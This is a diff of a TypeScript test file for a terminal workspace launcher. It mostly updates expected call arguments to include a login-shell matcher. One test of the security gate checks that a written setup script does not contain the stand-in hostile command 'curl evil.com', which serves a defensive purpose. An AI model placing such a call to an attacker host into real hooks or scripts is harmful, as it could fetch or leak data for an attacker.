@@ -205,6 +205,8 @@ function resolveConfigWithMockedSummon(targetDir: string, overrides: CLIOverride
   return resolveConfig(targetDir, overrides, [...project].map(([key, value]) => `${key}=${value}`).join("\n"));
 }
 const ANY_LAUNCH_ID = expect.stringMatching(LAUNCH_ID_RE);
+/** The login shell the Ghostty backend resolves once and passes to the script and the setup file (BE-M3). */
+const ANY_LOGIN_SHELL = expect.stringMatching(/^\//);
 
 let savedSummonWorkspace: string | undefined;
 
@@ -338,8 +340,8 @@ describe("script execution", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -354,8 +356,8 @@ describe("script execution", () => {
       null,
       undefined,
       "api",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 });
@@ -884,8 +886,8 @@ describe("falsy sidebarCommand guard", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -904,8 +906,8 @@ describe("falsy sidebarCommand guard", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -922,8 +924,8 @@ describe("falsy sidebarCommand guard", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 });
@@ -1023,8 +1025,8 @@ describe("command resolution cache for shared binaries (#61)", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 });
@@ -1122,8 +1124,8 @@ describe("path resolution", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -1146,8 +1148,8 @@ describe("path resolution", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 });
@@ -1570,8 +1572,8 @@ describe("shell metacharacter confirmation (#90)", () => {
         "/mock/.config/summon/starship/tokyo-night.toml",
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
     });
 
@@ -1586,8 +1588,8 @@ describe("shell metacharacter confirmation (#90)", () => {
         null,
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
     });
 
@@ -1609,8 +1611,8 @@ describe("shell metacharacter confirmation (#90)", () => {
         null,
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
       warnSpy.mockRestore();
     });
@@ -1633,8 +1635,8 @@ describe("shell metacharacter confirmation (#90)", () => {
         null,
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
       warnSpy.mockRestore();
     });
@@ -1696,8 +1698,8 @@ describe("shell metacharacter confirmation (#90)", () => {
         "/mock/.config/summon/starship/tokyo-night.toml",
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
       logSpy.mockRestore();
     });
@@ -1872,8 +1874,8 @@ describe("on-start hook (#107)", () => {
         null,
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
     });
 
@@ -2093,8 +2095,8 @@ describe("custom tree layout integration (Phase 4)", () => {
         "/mock/.config/summon/starship/gruvbox-rainbow.toml",
         undefined,
         "workspace",
-        undefined,
         ANY_LAUNCH_ID,
+        ANY_LOGIN_SHELL,
       );
       logSpy.mockRestore();
     });
@@ -2305,8 +2307,8 @@ describe("env vars passed to script generator (#168)", () => {
       null,
       { NODE_ENV: "production" },
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -2322,8 +2324,8 @@ describe("env vars passed to script generator (#168)", () => {
       null,
       { NODE_ENV: "production" },
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
     logSpy.mockRestore();
   });
@@ -2348,8 +2350,8 @@ describe("env vars passed to script generator (#168)", () => {
       null,
       { NODE_ENV: "test" },
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
   });
 
@@ -2374,8 +2376,8 @@ describe("env vars passed to script generator (#168)", () => {
       null,
       { MY_VAR: "hello" },
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
     logSpy.mockRestore();
   });
@@ -2440,8 +2442,8 @@ describe("tree dry-run without starship preset (#168)", () => {
       null,
       undefined,
       "workspace",
-      undefined,
       ANY_LAUNCH_ID,
+      ANY_LOGIN_SHELL,
     );
     logSpy.mockRestore();
   });
@@ -3266,7 +3268,10 @@ describe("QA-M3: security gate branches (trust + dangerous command skip)", () =>
       await launch("/tmp/workspace");
 
       expect(mockGenerateAppleScript).toHaveBeenCalled();
-      expect(mockGenerateAppleScript.mock.calls.at(-1)?.[5]).toBeUndefined();
+      // on-stop reaches the root pane only through its setup script (SE-M2): the one written has no hook.
+      const written = vi.mocked(mockedFs.writeFileSync).mock.calls.map((call) => String(call[1]));
+      expect(written.some((content) => content.includes("__summon_cleanup"))).toBe(true);
+      expect(written.some((content) => content.includes("curl evil.com"))).toBe(false);
       expect(stderrSpy).not.toHaveBeenCalledWith(
         expect.stringContaining("on-stop will run"),
       );
@@ -3942,7 +3947,7 @@ describe("backend seam (plan P15, Phase 1)", () => {
       launchId: ANY_LAUNCH_ID,
     }));
     const written = vi.mocked(status.publishStatus).mock.calls[0]?.[0];
-    const dryRunId = mockGenerateAppleScript.mock.calls[0]?.[6];
+    const dryRunId = mockGenerateAppleScript.mock.calls[0]?.[5];
     expect(written?.launchId).toBe(dryRunId);
     // AR-L2: the record keeps the key order it always had on disk (`native` follows `panes` when captured).
     expect(Object.keys(written!)).toEqual(["project", "directory", "pid", "startedAt", "layout", "panes", "source", "version", "launchId", "backend"]);
